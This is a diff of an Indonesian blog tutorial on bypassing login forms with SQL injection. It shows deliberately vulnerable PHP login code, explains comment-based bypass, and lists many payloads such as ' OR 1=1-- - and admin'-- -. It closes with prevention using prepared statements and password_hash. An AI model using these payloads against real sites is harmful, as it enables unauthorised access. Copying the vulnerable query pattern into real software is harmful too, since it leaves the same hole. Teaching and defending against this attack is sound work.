@@ -1,15 +1,15 @@
 ---
 title: SQL Injection Form Login Bypass
 date: '2018-12-08T09:26:00+07:00'
-lastmod: '2018-12-08T09:26:00+07:00'
+lastmod: '2026-12-14T03:00:00+07:00'
 url: /sql-injection-form-login-bypass/
-author: Danang Avan M
+author: Danang Avan Maulana
 categories:
 - Exploit
 - Hacking
 - SQL Injection
 tags: []
-description: SQL Injection merupakan salah teknik eksploitasi web yang cukup membahayakan dan sudah terbilang teknik yang sudah lama ada,…
+description: Cara kerja bypass form login dengan SQL injection, dari query yang rentan sampai payload seperti ' OR 1=1-- -, serta cara mencegahnya dengan prepared statement.
 wp_id: 2691
 authors:
 - dalpan
@@ -17,163 +17,128 @@ authors:
 
 [![](https://www.indusface.com/wp-content/uploads/2020/03/how-to-prevent-blind-sql-injection.png)](https://www.indusface.com/wp-content/uploads/2020/03/how-to-prevent-blind-sql-injection.png)
 
-SQL Injection merupakan salah teknik eksploitasi web yang cukup membahayakan dan sudah terbilang teknik yang sudah lama ada, namun hingga saat ini teknik tersebut masih cukup mumpuni dan efektif untuk dilakukan. Buktinya saat ini masih banyak website yang masih mempunyai penyakit vuln terhadap serangan SQL Injection ini.
+SQL injection adalah salah satu teknik eksploitasi web yang berbahaya. Tekniknya sudah lama dikenal, tapi sampai sekarang masih efektif karena masih banyak aplikasi web yang rentan.
 
-Inti dari penyebab bug ini yaitu terletak pada web programmer tersebut, anggap saja  
-ada kesalahan logika berpikir atau ketidaktahuaannya dalam membuat website yang aman (safe).
+Akar masalahnya ada di sisi pengembang: input pengguna langsung digabungkan ke dalam query SQL tanpa pemisahan yang aman, entah karena salah logika atau karena tidak tahu cara membuat query yang aman.
 
-**Sekilas tentang SQLi pada Form login :**
+> **Penting:** praktikkan hanya di lab sendiri (misalnya DVWA atau bWAPP) atau pada sistem yang sudah memberi izin tertulis.
 
-Kita tahu bahwa Form login itu merupakan gerbang atau pintu masuk yang nantinya akan dibedakan tingkatan pengunjung yang mencoba login, contohnya User biasa ataupun Administrator.
+## SQL injection pada form login
 
-Contoh file login :
+Form login adalah pintu masuk sebuah aplikasi. Di sinilah aplikasi membedakan siapa yang masuk, misalnya pengguna biasa atau administrator.
 
-```
------------ login.html --------------------------------------------------------------
+Contoh form login:
+
+```html
+<!-- login.html -->
 <form name="formlogin" method="POST" action="auth.php">
-<table>
-  <tr>
-    <td>Username</td>
-    <td>:</td>
-    <td><input type="text" name="username"></td>
-  </tr>
-  <tr>
-    <td>Password</td>
-    <td>:</td>
-    <td><input type="Password" name="password"></td>
-  </tr>
-  <tr>
-    <td></td>
-    <td></td>
-    <td><input type="Submit" name="login" value="Login"></td>
-  </tr>
-</table>
+  Username: <input type="text" name="username"><br>
+  Password: <input type="password" name="password"><br>
+  <input type="submit" name="login" value="Login">
 </form>
----------------------------------------------------------------------------------------
 ```
 
-Kedua, ada script untuk memvalidasi username dan password yang dimasukkan user.  
-Misal, namanya adalah auth.php
+Lalu ada script untuk memvalidasi username dan password, misalnya `auth.php`:
 
-```
------------ auth.php ------------------------------------------------------------------
+```php
 <?php
-// bikin koneksi database
-if($_POST['login']=="Login"){
-  $user = $_POST['username'];         // ambil username
-  $pass = md5($_POST['password']);    // ambil password lalu jadikan md5
+// auth.php (CONTOH KODE RENTAN, jangan dipakai)
+if ($_POST['login'] == "Login") {
+    $user = $_POST['username'];       // ambil username
+    $pass = md5($_POST['password']);  // ambil password lalu ubah ke MD5
 
-  $q = pg_query("SELECT * FROM users WHERE username='$user' AND password='$pass'");
-  
-  //-- bla bla bla, dan seterusnya --
+    $q = pg_query("SELECT * FROM users WHERE username='$user' AND password='$pass'");
+    // jika query mengembalikan baris, user dianggap berhasil login
 }
 ?>
----------------------------------------------------------------------------------------
 ```
 
-Selanjutnya, misalkan struktur tabel “users” sebagai berikut:
+Misalkan tabel `users` berisi:
 
-```
-+----------+------------------------------------+
-
-|u : admin, p : 21232f297a57a5a743894a0e4a801fc3|
-
-+----------+------------------------------------+
-
-|
-
-+----------+--------------------------------------------------------------------------------+
-
-| SELECT * FROM users WHERE username='admin' AND password='21232f297a57a5a743894a0e4a801fc3'|
-
-+-------------------------------------------------------------------------------------------+
+```text
+username | password
+---------+----------------------------------
+admin    | 21232f297a57a5a743894a0e4a801fc3   (MD5 dari "admin")
 ```
 
-Perhatikan, kita fokus pada “password”. Dari proses di atas, kita tahu bahwa setiap password  
-yang diberikan akan diubah ke dalam bentuk md5, baru kemudian dicocokkan pada data dalam database  
-user (baca: tabel user). Hal itulah yang akan menjadi teknik yang bisa dibilang sederhana namun begitu mematikan.
+Saat login normal dengan `admin` / `admin`, query yang dijalankan adalah:
 
-**Tahap Eksekusi :**
-
-Untuk melakukan teknik serangan SQL Injection, seharusnya kita minimal tahu fungsi cara memanggil atau perintah-perintah SQL (SQL Command). Misalnya penggunaan komentar, ada yang menggunakan “–” atau “/\*\*/”. Secara logika, kita bisa melakukan bypass terhadap form login dengan teknik tersebut. sederhana bukan? Misalkan kita masukkan username = ”–‘, dan password dikosongkan.  
-maka perintah SQL diatas akan berubah menjadi seperti ini:
-
-```
-SELECT * FROM users WHERE username=''--' AND password='d41d8cd98f00b204e9800998ecf8427e'
+```sql
+SELECT * FROM users WHERE username='admin' AND password='21232f297a57a5a743894a0e4a801fc3'
 ```
 
-ket: ‘d41d8cd98f00b204e9800998ecf8427e’ adalah bentuk md5 dari karakter kosong / tidak ada.
+Perhatikan bahwa password diubah ke MD5 dulu sebelum dimasukkan ke query, jadi kolom password tidak bisa disuntik. Yang bisa disuntik adalah **username**, karena nilainya langsung disisipkan ke query apa adanya.
 
-Maka, perintah SQL yang akan dieksekusi hanya :
+## Eksekusi
 
+Untuk melakukan SQL injection, minimal kita perlu paham sintaks SQL dasar, terutama **komentar**: `--` (di MySQL harus diikuti spasi, sehingga sering ditulis `-- -`), `#` (khusus MySQL), atau `/* ... */`.
+
+Misalkan kita mengisi username dengan `'-- -` dan password dikosongkan. Query berubah menjadi:
+
+```sql
+SELECT * FROM users WHERE username=''-- -' AND password='d41d8cd98f00b204e9800998ecf8427e'
 ```
+
+(`d41d8cd98f00b204e9800998ecf8427e` adalah MD5 dari string kosong.)
+
+Semua yang ada setelah `--` dianggap komentar, sehingga yang benar-benar dieksekusi hanyalah:
+
+```sql
 SELECT * FROM users WHERE username=''
 ```
 
-Sedangkan sisanya menjadi komentar lantaran ini, ‘–‘. Nah, begitulah ceritanya kenapa kita bisa  
-menggunakan teknik SQL Injection untuk mem-bybass Form Login.
+Pengecekan password hilang. Tapi kita belum bisa masuk, karena tidak ada user dengan username kosong. Supaya query mengembalikan baris, kondisinya harus bernilai **TRUE**, misalnya:
 
-Selanjutnya, agar kita bisa dikenali sebagai user tertentu, maka perintah SQL kita harus bernilai  
-TRUE. Jika kita hanya menggunakan string ” ‘– ” (tanpa double kutip), maka kita tidak akan  
-dikenali oleh sistem karena username ” tidak ada. Untuk itu, kita bisa menambahkan pernyataan  
-yang bernilai TRUE, misalnya:
+```text
+' OR true-- -
+' OR 1=1-- -
+' OR 'a'='a'-- -
+```
 
-‘ or true–  
-‘ or 1=1–  
-‘ or ‘a’=’a’–
+Query `SELECT * FROM users WHERE username='' OR 1=1-- -...` mengembalikan semua baris tabel. Aplikasi yang hanya mengecek "ada baris atau tidak" biasanya akan membuat kita login sebagai baris pertama, yang sering kali adalah administrator.
 
-Di lain pihak, kalau misalnya kita sudah tahu username-nya, namun tidak tahu passwordnya, kita bisa  
-menggunakan teknik seperti ini:
+Kalau kita sudah tahu username-nya tapi tidak tahu password, cukup:
 
-admin’–  
-admin’ or true–  
-admin’ or ‘1’=’1′–
+```text
+admin'-- -
+admin' OR '1'='1'-- -
+```
 
-Dengan teknik yang sederhana tersebut, kita bisa menjadi user (atau bahkan administrator) dalam  
-website tersebut.
+## Variasi payload
 
-Berikut beberapa kode Bypass Lainya :
+Bentuk payload menyesuaikan cara query ditulis (kutip tunggal, kutip ganda, tanda kurung) dan jenis database:
 
-- ‘ or ‘1’=’1
-- ‘ or ‘x’=’x
-- ‘ or 0=0 —
-- ” or 0=0 —
-- or 0=0 —
-- ‘ or 0=0 #
-- ” or 0=0 #
-- or 0=0 #
-- ‘ or ‘x’=’x
-- ” or “x”=”x
-- ‘) or (‘x’=’x
-- ‘ or 1=1–
-- ” or 1=1–
-- or 1=1–
-- ‘ or a=a–
-- ” or “a”=”a
-- ‘) or (‘a’=’a
-- “) or (“a”=”a
-- hi” or “a”=”a
-- hi” or 1=1 —
-- hi’ or 1=1 —
-- ‘or’1=1’
-- ==
-- and 1=1–
-- and 1=1
-- ‘ or ‘one’=’one–
-- ‘ or ‘one’=’one
-- ‘ and ‘one’=’one
-- ‘ and ‘one’=’one–
-- 1′) and ‘1’=’1–
-- admin’ —
-- admin’ #admin’/\*
-- or 1=1–
-- or 1=1#
-- or 1=1/\*
-- ) or ‘1’=’1–
-- ) or (‘1’=’1–
-- ‘ or ‘1’=’1
-- ‘ or ‘x’=’x
-- ‘ or 1=1 limit 1 — -+
-- ‘=”or’
+```text
+' OR '1'='1
+' OR 'x'='x
+' OR 0=0-- -
+" OR 0=0-- -
+' OR 0=0 #
+" OR "x"="x
+') OR ('x'='x
+") OR ("a"="a
+' OR 1=1 LIMIT 1-- -
+admin'#
+admin'/*
+1') AND '1'='1'-- -
+```
 
-Source : Exploit-db
+Sumber kumpulan payload: Exploit-DB dan berbagai cheat sheet SQL injection.
+
+## Cara mencegahnya
+
+- **Gunakan prepared statement / parameterized query.** Ini satu-satunya perbaikan yang benar, karena data dan perintah SQL dikirim terpisah sehingga input tidak pernah dianggap sebagai bagian dari query:
+
+  ```php
+  <?php
+  $stmt = $pdo->prepare('SELECT id, password_hash FROM users WHERE username = ?');
+  $stmt->execute([$_POST['username']]);
+  $row = $stmt->fetch();
+  if ($row && password_verify($_POST['password'], $row['password_hash'])) {
+      // login berhasil
+  }
+  ```
+
+- **Jangan menyimpan password dengan MD5.** MD5 sangat cepat untuk ditebak dan banyak hash-nya sudah ada di tabel *rainbow*. Gunakan `password_hash()` (bcrypt atau Argon2).
+- **Jangan menilai login hanya dari "query mengembalikan baris".** Ambil satu user berdasarkan username, lalu verifikasi password-nya di kode.
+- Batasi percobaan login dan tampilkan pesan error yang umum, tanpa membocorkan error database.
